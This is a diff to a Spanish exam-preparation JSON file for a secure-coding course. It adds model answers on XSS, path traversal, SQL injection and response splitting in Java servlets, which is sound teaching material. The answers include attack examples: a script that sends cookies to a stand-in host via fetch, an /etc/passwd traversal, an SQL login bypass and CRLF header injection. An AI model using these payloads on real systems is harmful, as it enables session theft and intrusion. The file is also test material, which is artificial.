@@ -26,7 +26,10 @@
       ],
       "tip": "El profesor insistió en clase en la diferencia entre la clase insegura (Statement, concatenando) y la segura (PreparedStatement), y en que la validación se hace siempre en el lado servidor. Para la asignatura hay batería de ejemplos de código Java vulnerable y su solución: practica este esquema (vulnerabilidad, explotación, corrección).",
       "fromClass": true,
-      "sections": ["inyeccion-sql", "validacion-entrada"]
+      "sections": [
+        "inyeccion-sql",
+        "validacion-entrada"
+      ]
     },
     {
       "id": "sistemas-t06-d2",
@@ -48,7 +51,9 @@
         "La **canonicalización** convierte el dato a su forma única y estándar, deshaciendo codificaciones. Se hace antes de validar porque el atacante disfraza el ataque. Por ejemplo, `%2E%2E%2Fetc%2Fpasswd` no contiene «../» a simple vista y un filtro ingenuo lo deja pasar; tras decodificarlo queda `../etc/passwd` y el filtro lo bloquea. No hay que confundirla con cifrar: no oculta nada, al contrario."
       ],
       "fromClass": false,
-      "sections": ["validacion-entrada"]
+      "sections": [
+        "validacion-entrada"
+      ]
     },
     {
       "id": "sistemas-t06-d3",
@@ -74,7 +79,11 @@
       ],
       "tip": "En clase se mostró también el atributo HttpOnly de la cookie (impide que el JavaScript lea la cookie de sesión) y SameSite. Puedes citarlos como refuerzo, pero la defensa principal del XSS sigue siendo codificar la salida.",
       "fromClass": true,
-      "sections": ["xss", "csrf", "salida-cripto"]
+      "sections": [
+        "xss",
+        "csrf",
+        "salida-cripto"
+      ]
     },
     {
       "id": "sistemas-t06-d4",
@@ -96,7 +105,9 @@
         "Además, el acceso a los logs se restringe a personas autorizadas y se usa una función **hash** para comprobar que nadie ha alterado las entradas."
       ],
       "fromClass": false,
-      "sections": ["errores-registros"]
+      "sections": [
+        "errores-registros"
+      ]
     },
     {
       "id": "sistemas-t06-d5",
@@ -118,7 +129,9 @@
         "Codificar en **Base64** no es cifrar: se decodifica en un segundo. Partir el secreto en varias constantes o renombrar la variable tampoco sirve: el secreto sigue estando en el código."
       ],
       "fromClass": false,
-      "sections": ["credenciales-recursos"]
+      "sections": [
+        "credenciales-recursos"
+      ]
     },
     {
       "id": "sistemas-t06-d6",
@@ -140,7 +153,9 @@
       ],
       "tip": "Si preguntan cuándo es más barato corregir un fallo: lo antes posible, nunca en producción.",
       "fromClass": false,
-      "sections": ["desarrollo-seguro"]
+      "sections": [
+        "desarrollo-seguro"
+      ]
     },
     {
       "id": "sistemas-t06-d7",
@@ -162,7 +177,121 @@
       ],
       "tip": "Si ves «manipular cabeceras» o «%0d%0a», piensa en CWE-113, no en inyección SQL.",
       "fromClass": false,
-      "sections": ["response-splitting", "validacion-entrada"]
+      "sections": [
+        "response-splitting",
+        "validacion-entrada"
+      ]
+    },
+    {
+      "id": "sistemas-t06-d8",
+      "kind": "larga",
+      "points": 3,
+      "minutes": 20,
+      "prompt": "Analiza el código. Nombra y explica la vulnerabilidad, indica en qué línea entra el dato no fiable (SOURCE) y en cuál se usa de forma peligrosa (SINK), pon un ejemplo de ataque y escribe el código corregido.\n 1  protected void doGet(HttpServletRequest request,\n 2          HttpServletResponse response) throws IOException {\n 3      String ciudad = request.getParameter(\"ciudad\");\n 4      PrintWriter out = response.getWriter();\n 5      response.setContentType(\"text/html\");\n 6      if (ciudad != null) {\n 7          out.println(\"<h1>Resultados</h1>\");\n 8          out.println(\"<p>Hoteles en \" + ciudad + \"</p>\");\n 9      }\n10  }",
+      "keyPoints": [
+        "Nombra el cross-site scripting (XSS, CWE-79) y dice que es reflejado",
+        "Explica que el dato se escribe en la página sin codificar y el navegador lo ejecuta",
+        "SOURCE: línea 3, request.getParameter(\"ciudad\")",
+        "SINK: línea 8, out.println con la variable ciudad",
+        "Ejemplo de ataque con una etiqueta script en el parámetro",
+        "Corrige con Encode.forHtml(ciudad) al escribir y explica por qué funciona"
+      ],
+      "model": [
+        "**Vulnerabilidad: cross-site scripting (XSS) reflejado, CWE-79.** La página muestra un dato del usuario sin codificarlo. Si el dato contiene JavaScript, el navegador de la víctima lo ejecuta como si fuera parte de la web. Es reflejado porque va de la petición a la respuesta sin guardarse.",
+        "**SOURCE: línea 3.** `request.getParameter(\"ciudad\")` lee un parámetro que controla quien hace la petición. **SINK: línea 8.** `out.println` escribe esa variable dentro del HTML. La línea 7 no es peligrosa: su texto es fijo.",
+        "**Ejemplo de ataque.** El atacante envía a la víctima un enlace con `?ciudad=<script>fetch(\"https://malo.example/?c=\"+document.cookie)</script>`. Al abrirlo, el script envía la cookie de sesión al atacante.",
+        "**Corrección.** La línea 8 pasa a ser `out.println(\"<p>Hoteles en \" + Encode.forHtml(ciudad) + \"</p>\");`. El navegador recibe `&lt;script&gt;` y lo muestra como texto, sin ejecutarlo.",
+        "**Refuerzos.** Validar la ciudad con una lista blanca, añadir la cabecera Content-Security-Policy y marcar la cookie como HttpOnly. Ninguno sustituye a la codificación de la salida."
+      ],
+      "tip": "Busca primero dónde entra el dato y síguelo hasta donde se usa. Después, di el número de cada línea: se puntúa aparte.",
+      "sections": [
+        "source-sink",
+        "xss"
+      ]
+    },
+    {
+      "id": "sistemas-t06-d9",
+      "kind": "larga",
+      "points": 3,
+      "minutes": 20,
+      "prompt": "Analiza el código. Nombra y explica la vulnerabilidad, indica en qué línea entra el dato no fiable (SOURCE) y en cuál se usa de forma peligrosa (SINK), pon un ejemplo de ataque y escribe el código corregido.\n 1  protected void doGet(HttpServletRequest request,\n 2          HttpServletResponse response) throws IOException {\n 3      String informe = request.getParameter(\"informe\");\n 4      String carpeta = \"/var/www/data/informes/\";\n 5      File fichero = new File(carpeta + informe);\n 6      if (fichero.exists()) {\n 7          FileInputStream in = new FileInputStream(fichero);\n 8          in.transferTo(response.getOutputStream());\n 9          in.close();\n10      }\n11  }",
+      "keyPoints": [
+        "Nombra el path traversal (CWE-22)",
+        "Explica que con ../ se sale de la carpeta permitida",
+        "SOURCE: línea 3, request.getParameter(\"informe\")",
+        "SINK: línea 7, new FileInputStream(fichero)",
+        "Ejemplo de ataque que llega a /etc/passwd",
+        "Corrige con lista blanca, o con la ruta canónica y la comprobación de la carpeta base",
+        "Responde 403 si la ruta no es válida"
+      ],
+      "model": [
+        "**Vulnerabilidad: path traversal, CWE-22.** El nombre del fichero llega del usuario y se une a la carpeta sin comprobarlo. Con `../` se sube de carpeta y se leen archivos que no debían ser públicos.",
+        "**SOURCE: línea 3.** `request.getParameter(\"informe\")`. En la línea 5 la ruta queda contaminada. **SINK: línea 7.** `new FileInputStream(fichero)` abre el fichero. Comprobar que existe (línea 6) no protege: `/etc/passwd` también existe.",
+        "**Ejemplo de ataque.** `?informe=../../../../etc/passwd`. La ruta `/var/www/data/informes/../../../../etc/passwd` se resuelve como `/etc/passwd`.",
+        "**Corrección, entre las líneas 5 y 6.** `File base = new File(carpeta);` y `if (!fichero.getCanonicalPath().startsWith(base.getCanonicalPath() + File.separator)) { response.sendError(403); return; }`. La ruta canónica ya no contiene `..`, así que se puede comprobar si sigue dentro de la carpeta.",
+        "**Alternativa mejor si los informes son conocidos:** una lista blanca, `if (!PERMITIDOS.contains(informe)) { response.sendError(403); return; }`. Como refuerzo, ejecutar la aplicación con un usuario que solo pueda leer esa carpeta."
+      ],
+      "tip": "La línea que construye la ruta no es el SINK. El SINK es la que abre, lee o borra el fichero.",
+      "sections": [
+        "source-sink",
+        "rutas-comandos"
+      ]
+    },
+    {
+      "id": "sistemas-t06-d10",
+      "kind": "larga",
+      "points": 3,
+      "minutes": 20,
+      "prompt": "Analiza el código. Nombra y explica la vulnerabilidad, indica en qué línea entra el dato no fiable (SOURCE) y en cuál se usa de forma peligrosa (SINK), pon un ejemplo de ataque y escribe el código corregido.\n 1  protected void doPost(HttpServletRequest request,\n 2          HttpServletResponse response) throws Exception {\n 3      String correo = request.getParameter(\"correo\");\n 4      String clave = request.getParameter(\"clave\");\n 5      String sql = \"SELECT id FROM clientes WHERE correo = '\"\n 6              + correo + \"' AND clave = '\" + hash(clave) + \"'\";\n 7      Statement st = conexion.createStatement();\n 8      ResultSet rs = st.executeQuery(sql);\n 9      if (rs.next()) {\n10          iniciarSesion(request, rs.getInt(\"id\"));\n11      }\n12  }",
+      "keyPoints": [
+        "Nombra la inyección SQL (CWE-89)",
+        "Explica que el dato se concatena y cambia la estructura de la consulta",
+        "SOURCE: línea 3, request.getParameter(\"correo\")",
+        "Explica que la clave no permite inyectar porque antes se convierte en hash",
+        "SINK: línea 8, executeQuery(sql)",
+        "Ejemplo de ataque que entra sin conocer la clave",
+        "Corrige con PreparedStatement, interrogaciones y setString"
+      ],
+      "model": [
+        "**Vulnerabilidad: inyección SQL, CWE-89.** La consulta se forma uniendo texto. Si el dato contiene una comilla, deja de ser un valor y pasa a formar parte de la orden.",
+        "**SOURCE: línea 3.** El correo llega tal como lo escribe el usuario. La clave (línea 4) también es un dato no fiable, pero se convierte en hash antes de unirla, y un hash no contiene comillas. **SINK: línea 8.** `st.executeQuery(sql)` ejecuta la consulta contaminada.",
+        "**Ejemplo de ataque.** En el correo se escribe `ana@example.com' -- ` (con un espacio al final). Los dos guiones convierten el resto en comentario y la comprobación de la clave desaparece: se entra en la cuenta de Ana sin saberla.",
+        "**Corrección.** `PreparedStatement ps = conexion.prepareStatement(\"SELECT id FROM clientes WHERE correo = ? AND clave = ?\");`, `ps.setString(1, correo);`, `ps.setString(2, hash(clave));` y `ResultSet rs = ps.executeQuery();`. La estructura se fija antes de recibir los datos, así que el correo siempre se trata como un valor.",
+        "**Refuerzos.** Validar el formato del correo y usar un usuario de base de datos con los permisos mínimos."
+      ],
+      "tip": "Si hay varios parámetros, comprueba cuál llega de verdad al SINK sin tratar. Explicarlo demuestra que se ha entendido el código.",
+      "sections": [
+        "source-sink",
+        "inyeccion-sql"
+      ]
+    },
+    {
+      "id": "sistemas-t06-d11",
+      "kind": "larga",
+      "points": 3,
+      "minutes": 20,
+      "prompt": "Analiza el código. Nombra y explica la vulnerabilidad, indica en qué línea entra el dato no fiable (SOURCE) y en cuál se usa de forma peligrosa (SINK), pon un ejemplo de ataque y escribe el código corregido.\n 1  protected void doGet(HttpServletRequest request,\n 2          HttpServletResponse response) throws IOException {\n 3      String idioma = request.getParameter(\"idioma\");\n 4      if (idioma == null) {\n 5          idioma = \"es\";\n 6      }\n 7      response.setHeader(\"Set-Cookie\", \"idioma=\" + idioma);\n 8      response.sendRedirect(\"/inicio\");\n 9  }",
+      "keyPoints": [
+        "Nombra el HTTP response splitting (CWE-113)",
+        "Explica que CR y LF separan las cabeceras de una respuesta HTTP",
+        "SOURCE: línea 3, request.getParameter(\"idioma\")",
+        "SINK: línea 7, response.setHeader con el dato",
+        "Ejemplo de ataque con %0d%0a",
+        "Corrige con lista blanca de idiomas o eliminando CR y LF",
+        "Cita una consecuencia: cookie falsa, XSS o caché envenenada"
+      ],
+      "model": [
+        "**Vulnerabilidad: HTTP response splitting, CWE-113.** El dato del usuario se escribe en una cabecera. En HTTP, un retorno de carro y un salto de línea (CR y LF) terminan una cabecera y empiezan otra. Si el dato los contiene, el atacante añade cabeceras o incluso una segunda respuesta.",
+        "**SOURCE: línea 3.** `request.getParameter(\"idioma\")`. El valor de la línea 5 es fijo y no es peligroso. **SINK: línea 7.** `response.setHeader` coloca el dato en la respuesta.",
+        "**Ejemplo de ataque.** `?idioma=es%0d%0aSet-Cookie:%20rol=admin`. El servidor envía una segunda cabecera, `Set-Cookie: rol=admin`. Con dos saltos seguidos terminan las cabeceras y el atacante escribe el cuerpo de la página, lo que permite un XSS o guardar una página falsa en una caché.",
+        "**Corrección, antes de la línea 7.** Hay pocos idiomas, así que lo mejor es una lista blanca: `if (!Set.of(\"es\", \"en\", \"fr\").contains(idioma)) { idioma = \"es\"; }`. Si el valor fuera libre: `idioma = idioma.replaceAll(\"[\\r\\n]\", \"\");`.",
+        "**Nota.** Los servidores actuales suelen rechazar CR y LF en las cabeceras. Aun así se corrige en el código, para no depender de la versión del servidor."
+      ],
+      "tip": "Si el dato acaba en una cabecera o en una cookie, piensa en response splitting. Si acaba en el HTML, piensa en XSS.",
+      "sections": [
+        "source-sink",
+        "response-splitting"
+      ]
     }
   ],
   "cases": [
@@ -208,7 +337,10 @@
         }
       ],
       "tip": "Estructura cada respuesta igual: nombre y CWE, cómo se explota con un ejemplo, y corrección principal más refuerzo. El profesor anunció ejercicios de código Java vulnerable con su solución.",
-      "sections": ["rutas-comandos", "autorizacion-subidas"]
+      "sections": [
+        "rutas-comandos",
+        "autorizacion-subidas"
+      ]
     },
     {
       "id": "sistemas-t06-c2",
@@ -238,7 +370,9 @@
           ]
         }
       ],
-      "sections": ["xxe-ssrf"]
+      "sections": [
+        "xxe-ssrf"
+      ]
     }
   ],
   "order": [
@@ -253,7 +387,9 @@
         "El Servlet ve una sesión correcta y borra la cuenta sin consentimiento de Alice"
       ],
       "why": "El ataque solo funciona si primero existe una sesión válida de la víctima; después el atacante prepara la trampa, consigue la visita y el navegador hace el resto porque adjunta la cookie a cualquier petición hacia el banco.",
-      "sections": ["csrf"]
+      "sections": [
+        "csrf"
+      ]
     },
     {
       "id": "sistemas-t06-o2",
@@ -265,7 +401,9 @@
         "Si no coincide, la petición se rechaza"
       ],
       "why": "El token tiene que existir en la sesión antes de enviarse al formulario, y solo se puede comprobar cuando llega la petición que cambia algo.",
-      "sections": ["csrf"]
+      "sections": [
+        "csrf"
+      ]
     }
   ]
 }
